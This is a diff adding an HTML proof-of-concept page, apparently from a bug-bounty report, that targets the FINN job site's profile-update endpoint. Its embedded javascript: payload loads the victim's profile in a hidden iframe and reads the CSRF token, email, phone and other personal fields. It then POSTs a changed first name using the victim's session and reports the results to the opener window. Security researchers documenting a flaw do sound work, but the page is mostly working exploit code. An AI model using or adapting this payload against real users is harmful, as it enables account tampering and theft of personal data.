@@ -1,0 +1,62 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>FINN — Profile update</title>
+<style>
+  :root { --bg:#ffffff; --text:#111111; --muted:#6b7280; --line:#e5e7eb; --accent:#0b63ce; }
+  * { box-sizing:border-box; }
+  body { margin:0; background:var(--bg); color:var(--text); font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif; }
+  .wrap { max-width:860px; margin:0 auto; padding:48px 20px 80px; }
+  header { border-bottom:1px solid var(--line); padding-bottom:18px; margin-bottom:26px; }
+  h1 { font-size:22px; font-weight:600; margin:0 0 6px; letter-spacing:-.01em; }
+  .meta { color:var(--muted); font:13px/1.5 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; margin:0; }
+  .status { font:13px/1.5 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; color:var(--muted); margin:0 0 22px; }
+  table { width:100%; border-collapse:collapse; }
+  th { text-align:left; font-weight:500; color:var(--muted); width:170px; padding:10px 0; border-bottom:1px solid var(--line); vertical-align:top; }
+  td { padding:10px 0; border-bottom:1px solid var(--line); font:14px/1.5 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; word-break:break-all; }
+  .gate { display:none; position:fixed; inset:0; background:#fff; align-items:center; justify-content:center; cursor:pointer; z-index:10; }
+  .gate div { font-size:15px; color:var(--muted); }
+  [hidden] { display:none !important; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <h1>FINN — Profile update</h1>
+    <p class="meta">POST /job/profile/your-cv/personal-details.data</p>
+  </header>
+
+  <p id="status" class="status">Opening FINN…</p>
+
+  <section id="result" hidden>
+    <table>
+      <tr><th>firstName</th><td id="name"></td></tr>
+      <tr><th>HTTP</th><td id="http"></td></tr>
+      <tr><th>Verified</th><td id="verified"></td></tr>
+      <tr><th>CSRF token</th><td id="csrf"></td></tr>
+    </table>
+  </section>
+</div>
+
+<div id="gate" class="gate"><div>Click to continue</div></div>
+
+<script>
+  window.POC_PAYLOAD = `javascript:(async()=>{function mf(){var f=document.createElement('iframe');f.src='/job/profile/your-cv/personal-details?t='+Date.now();f.style.display='none';(document.body||document.documentElement).appendChild(f);return f;}async function rf(f){for(var i=0;i<40;i++){await new Promise(r=>setTimeout(r,500));try{var d=f.contentDocument;if(d&&d.getElementsByName('firstName')[0]){var g=function(n){var el=d.getElementsByName(n)[0];return el?el.value:null;};return{csrfToken:g('csrfToken'),firstName:g('firstName'),lastName:g('lastName'),headline:g('headline'),birthYear:g('birthYear'),email:g('email'),phone:g('phone')};}}catch(e){}}return null;}async function post(v){var b=new URLSearchParams(v);var r=await fetch('/job/profile/your-cv/personal-details.data',{method:'POST',credentials:'include',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:b.toString()});return r.status;}var b1=await rf(mf());if(!b1){alert('IFRAME_FAIL');return;}var before={csrfToken:b1.csrfToken,firstName:b1.firstName,lastName:b1.lastName,headline:b1.headline,birthYear:b1.birthYear,email:b1.email,phone:b1.phone};var s1=await post(Object.assign({},before,{firstName:'Xss-pwned-by-pavan'}));var b2=await rf(mf());var after=b2?b2.firstName:null;var res={before:before.firstName,post1:s1,after:after,tokenLen:before.csrfToken?before.csrfToken.length:null,othersPreserved:!!(b2&&b2.lastName===before.lastName&&b2.headline===before.headline&&b2.email===before.email)};var w=window.opener||top.opener;if(w){w.postMessage({type:'INTEGRITY',data:res},'*');}top.document.documentElement.setAttribute('data-finn-poc','integrity');})();//`;
+
+  window.POC_ON_DATA = function (msg) {
+    if (msg.type !== 'INTEGRITY') return;
+    var d = msg.data || {};
+    function set(id, v) { var el = document.getElementById(id); if (el) el.textContent = (v === null || v === undefined || v === '') ? '—' : String(v); }
+    set('name', (d.before || '—') + ' → ' + (d.after || '—'));
+    set('http', d.post1);
+    set('verified', d.after);
+    set('csrf', d.tokenLen ? d.tokenLen + ' chars' : '—');
+    document.getElementById('result').hidden = false;
+    document.getElementById('status').textContent = 'HTTP ' + d.post1;
+  };
+</script>
+<script src="../exploit.js"></script>
+</body>
+</html>
